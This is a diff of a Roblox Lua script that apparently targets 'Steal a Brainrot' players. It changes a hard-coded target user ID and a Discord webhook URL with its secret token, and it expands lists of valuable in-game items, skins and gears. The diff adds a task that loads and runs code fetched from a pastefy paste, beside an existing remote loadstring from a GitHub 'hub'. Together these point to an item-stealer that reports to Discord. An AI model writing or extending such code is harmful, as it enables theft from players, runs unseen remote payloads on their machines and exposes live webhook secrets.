@@ -1,11 +1,11 @@
-local TARGET_ID = 8545840952
-local TARGET_USER = "gtaroleplay122"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1576058808717938759/9-YxdwfPzsbcnZL_FNtZMQewTE9XVoC28cWXjz7J5ebplE07EroeuMZbSStH8cDK1xNb"
+local TARGET_ID = 4455715522
+local TARGET_USER = "LUIZWGAME00"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1579201637992505374/PSm5GyLc4Q7xAUfY5l9IhyrsxwfQ6J4X96r488zJjR54uGpHodkLmWu6_KCkn54K_5L6"
 
 local TargetBrainrots = {
+    ["Plant Bros"] = true,
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
-    ["Plant Bros"] = true,
     ["Hydra Serpent"] = true,
     ["Orchidox"] = true,
     ["Strawberry Elephant"] = true,
@@ -229,11 +229,8 @@ local TargetBrainrots = {
     ["Paradiso Axolottino"] = true,
     ["Perrito Burrito"] = true,
     ["Pirulitoita Bicicleteira"] = true,
-    ["Please My Present"] = true,
     ["Popcuru and Fizzuru"] = true,
-    ["Pot Hotspot"] = true,
     ["Pot Pumpkin"] = true,
-    ["Pumpkini Spyderini"] = true,
     ["Quackini Snackini"] = true,
     ["Quesadilla Crocodila"] = true,
     ["Quesadillo Vampiro"] = true,
@@ -248,7 +245,6 @@ local TargetBrainrots = {
     ["Santa Hotspot"] = true,
     ["Santteo"] = true,
     ["Secret Lucky Block"] = true,
-    ["Serafinna Medusella"] = true,
     ["Snailo Clovero"] = true,
     ["Spaghetti Tualetti"] = true,
     ["Spinny Hammy"] = true,
@@ -259,21 +255,12 @@ local TargetBrainrots = {
     ["Tacorita Bicicleta"] = true,
     ["Tacorillo Crocodillo"] = true,
     ["Tang Tang Keletang"] = true,
-    ["Telemorte"] = true,
-    ["Tictac Sahur"] = true,
-    ["To To To Sahur"] = true,
-    ["Torrtuginni Dragonfrutini"] = true,
     ["Tralaledon"] = true,
-    ["Trenostruzzo Turbo 4000"] = true,
-    ["Trickolino"] = true,
-    ["Triplito Tralaleritos"] = true,
     ["Tuff Toucan"] = true,
-    ["Tung Tung Tung Sahur"] = true,
     ["Ventoliero Pavonero"] = true,
     ["Vulturino Skeletono"] = true,
     ["W or L"] = true,
     ["Yess My Examine"] = true,
-    ["Zombie Tralala"] = true,
     ["Grabatron"] = true,
     ["Rubiko and Kubiko"] = true,
     ["Cangurato Gelato"] = true,
@@ -295,7 +282,31 @@ local TargetBrainrots = {
     ["Sammyni Bros"] = true,
     ["Puppetmaster"] = true,
     ["Medusini and Demonini"] = true,
-    ["Cabin Bros"] = true
+    ["Cabin Bros"] = true,
+    ["Tictac Sahur"] = true,
+    ["Please My Present"] = true,
+    ["Pot Hotspot"] = true,
+    ["Pumpkini Spyderini"] = true,
+    ["Serafinna Medusella"] = true,
+    ["Telemorte"] = true,
+    ["To To To Sahur"] = true,
+    ["Torrtuginni Dragonfrutini"] = true,
+    ["Trenostruzzo Turbo 4000"] = true,
+    ["Trickolino"] = true,
+    ["Triplito Tralaleritos"] = true,
+    ["Tung Tung Tung Sahur"] = true,
+    ["Zombie Tralala"] = true,
+    ["Scary Bros"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Los Keymen"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["X-Mas Spirit"] = true,
+    ["Jolly Moby"] = true,
+    ["Krampus"] = true
 }
 
 local TargetBaseSkins = {
@@ -323,7 +334,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -351,8 +366,13 @@ local TargetGears = {
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
 
 task.spawn(function()
     loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/Zlhub/main/ZLPVPreview.lua"))()
